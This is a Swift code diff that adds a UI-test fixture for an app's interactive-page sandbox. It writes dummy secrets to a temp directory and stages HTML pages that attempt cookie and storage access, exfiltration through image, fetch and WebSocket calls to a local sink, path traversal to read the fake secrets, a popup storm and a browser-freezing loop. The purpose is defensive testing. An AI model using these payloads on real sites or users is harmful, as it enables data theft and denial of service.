@@ -13,18 +13,32 @@ enum SidePanelFixture {
     case browserComment
     /// One agent's panel with a page that counts taps, beside a report.
     case page
+    /// Real isolated interactive-page sandbox fixture (`HERDR_SIDE_PANEL_FIXTURE=attack:<name>`).
+    case attack(String)
 
     /// The agent whose panel shows the fixture; nil for every agent.
-    var onlyAgent: String? { self == .page ? "herdr-app" : nil }
+    var onlyAgent: String? {
+        switch self {
+        case .page: return "herdr-app"
+        default: return nil
+        }
+    }
 
     static var current: SidePanelFixture? {
-        switch UITestConfig.environment["HERDR_SIDE_PANEL_FIXTURE"]?.lowercased() {
+        guard let raw = UITestConfig.environment["HERDR_SIDE_PANEL_FIXTURE"] else { return nil }
+        let lower = raw.lowercased()
+        switch lower {
         case "report": return .report
         case "start": return .start
         case "browser": return .browser
         case "browser-comment": return .browserComment
         case "page": return .page
-        default: return nil
+        default:
+            if lower.hasPrefix("attack:") {
+                let name = String(raw.dropFirst("attack:".count))
+                return name.isEmpty ? nil : .attack(name)
+            }
+            return nil
         }
     }
 
@@ -109,6 +123,144 @@ enum SidePanelFixture {
         }
     }
 
+    func pageAssetLoader(for file: ChatFile) -> InteractivePageAssetLoader? {
+        guard case .attack = self, file.id == "fixture-attack-page" else { return nil }
+        guard let dir = Self.stagedAttackDirectory() else { return nil }
+        return .localDirectory(dir)
+    }
+
+    private static var cachedAttackDir: URL?
+
+    private static func stagedAttackDirectory() -> URL? {
+        if let existing = cachedAttackDir, FileManager.default.fileExists(atPath: existing.path) {
+            return existing
+        }
+        let port = UITestConfig.environment["HERDR_ATTACK_SINK_PORT"] ?? "1"
+        let httpBase = "http://127.0.0.1:\(port)"
+        let wsBase = "ws://127.0.0.1:\(port)"
+
+        let tempBase = FileManager.default.temporaryDirectory.resolvingSymlinksInPath().standardizedFileURL
+        let root = tempBase.appendingPathComponent("herdr-ui-attack-\(UUID().uuidString)", isDirectory: true)
+        let pageDir = root.appendingPathComponent("page", isDirectory: true)
+        do {
+            try FileManager.default.createDirectory(at: pageDir, withIntermediateDirectories: true)
+            try Data("TOP_SECRET_OUTSIDE_ROOT".utf8).write(to: root.appendingPathComponent("outside-secret.txt"))
+            try Data("API_KEY=SECRET_DOTENV_VALUE".utf8).write(to: pageDir.appendingPathComponent(".env"))
+
+            let pages: [String: String] = [
+                "sample-calculator.html": """
+                <!doctype html>
+                <html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+                <title>Sample Calculator</title>
+                <style>body{font-family:-apple-system,sans-serif;padding:24px;background:#13162A;color:#F5F5FA;}button{font:inherit;padding:12px 18px;margin:4px;}</style>
+                </head><body>
+                <h1>Budget Calculator</h1>
+                <p id="display">0</p>
+                <div>
+                  <button id="k7" onclick="press('7')">7</button>
+                  <button id="kplus" onclick="op('+')">+</button>
+                  <button id="k5" onclick="press('5')">5</button>
+                  <button id="keq" onclick="eq()">=</button>
+                </div>
+                <script>
+                  var cur = '', acc = 0, pending = null;
+                  function press(d){ cur += d; document.getElementById('display').textContent = cur; }
+                  function op(o){ acc = Number(cur || 0); cur = ''; pending = o; }
+                  function eq(){ var v = pending === '+' ? acc + Number(cur || 0) : Number(cur || 0); cur = String(v); pending = null; document.getElementById('display').textContent = 'Result: ' + cur; }
+                </script>
+                </body></html>
+                """,
+                "02-storage-cookies.html": """
+                <!doctype html>
+                <html lang="en"><head><meta charset="utf-8"><title>Attack 02</title></head><body>
+                <h1 id="heading">Storage and Cookies</h1>
+                <p id="status">running</p>
+                <script>
+                  var result = {};
+                  try { localStorage.setItem('herdr_leak', 'v1'); result.ls = localStorage.getItem('herdr_leak'); } catch (e) { result.ls = 'blocked'; }
+                  try { document.cookie = 'herdr_cookie=v1; path=/'; result.cookie = document.cookie; } catch (e) { result.cookie = 'blocked'; }
+                  document.getElementById('status').textContent = 'STORAGE_DONE:' + JSON.stringify(result);
+                </script>
+                </body></html>
+                """,
+                "03-network-exfil.html": """
+                <!doctype html>
+                <html lang="en"><head><meta charset="utf-8"><title>Attack 03</title></head><body>
+                <h1 id="heading">Network Exfil</h1>
+                <p id="status">running</p>
+                <img id="exfil-img" src="\(httpBase)/img?leak=1" alt="probe">
+                <script>
+                  (async function () {
+                    var blocked = 0;
+                    try { await fetch('\(httpBase)/fetch?leak=1'); } catch (e) { blocked++; }
+                    try {
+                      await new Promise(function (resolve) {
+                        var ws = new WebSocket('\(wsBase)/ws');
+                        ws.onerror = function () { blocked++; resolve(); };
+                        ws.onopen = function () { ws.close(); resolve(); };
+                        setTimeout(resolve, 1200);
+                      });
+                    } catch (e) { blocked++; }
+                    document.getElementById('status').textContent = 'NET_DONE:blocked=' + blocked;
+                  })();
+                </script>
+                </body></html>
+                """,
+                "06-file-traversal.html": """
+                <!doctype html>
+                <html lang="en"><head><meta charset="utf-8"><title>Attack 06</title></head><body>
+                <h1 id="heading">File Traversal</h1>
+                <p id="status">running</p>
+                <script>
+                  (async function () {
+                    var leaked = false;
+                    var targets = ['../outside-secret.txt', '%2e%2e/outside-secret.txt', '.env'];
+                    for (var i = 0; i < targets.length; i++) {
+                      try {
+                        var r = await fetch(targets[i]);
+                        var t = await r.text();
+                        if (r.ok && (t.indexOf('TOP_SECRET') >= 0 || t.indexOf('SECRET_DOTENV') >= 0)) { leaked = true; }
+                      } catch (e) {}
+                    }
+                    document.getElementById('status').textContent = leaked ? 'TRAVERSAL_LEAKED' : 'TRAVERSAL_BLOCKED';
+                  })();
+                </script>
+                </body></html>
+                """,
+                "07-freeze-popups.html": """
+                <!doctype html>
+                <html lang="en"><head><meta charset="utf-8"><title>Attack 07</title></head><body>
+                <h1 id="heading">Popup Storm</h1>
+                <p id="status">running</p>
+                <script>
+                  var opened = 0;
+                  for (var i = 0; i < 8; i++) {
+                    try { if (window.open('\(httpBase)/popup?i=' + i, '_blank')) opened++; } catch (e) {}
+                  }
+                  document.getElementById('status').textContent = 'POPUPS_OPENED:' + opened;
+                </script>
+                </body></html>
+                """,
+                "08-freeze.html": """
+                <!doctype html>
+                <html lang="en"><head><meta charset="utf-8"><title>Attack 08</title></head><body>
+                <h1>Freezes in one second</h1>
+                <script>
+                  setTimeout(function () { for (;;) {} }, 600);
+                </script>
+                </body></html>
+                """,
+            ]
+            for (name, html) in pages {
+                try Data(html.utf8).write(to: pageDir.appendingPathComponent(name))
+            }
+            cachedAttackDir = pageDir
+            return pageDir
+        } catch {
+            return nil
+        }
+    }
+
     func apply(to tools: ChatTools) {
         switch self {
         case .report:
@@ -143,6 +295,28 @@ enum SidePanelFixture {
                 isOpen: true,
                 tabs: [.file(sample[0]), .file(sample[1])],
                 selection: .tab(SidePanelTab.file(sample[1]).id),
+                isFullSize: false,
+                phoneDetent: .full
+            )
+        case .attack(let name):
+            let nowMs = Int64(Date().timeIntervalSince1970 * 1000)
+            let entryName = name.hasSuffix(".html") ? name : "\(name).html"
+            let attackFile = ChatFile(
+                id: "fixture-attack-page",
+                title: entryName,
+                path: entryName,
+                kind: .page,
+                mime: "text/html",
+                size: 1_024,
+                namedAt: nowMs,
+                exists: true,
+                paneId: "w1:p1",
+                hostId: "fixture"
+            )
+            tools.panel = SidePanelState(
+                isOpen: true,
+                tabs: [.file(attackFile)],
+                selection: .tab(SidePanelTab.file(attackFile).id),
                 isFullSize: false,
                 phoneDetent: .full
             )
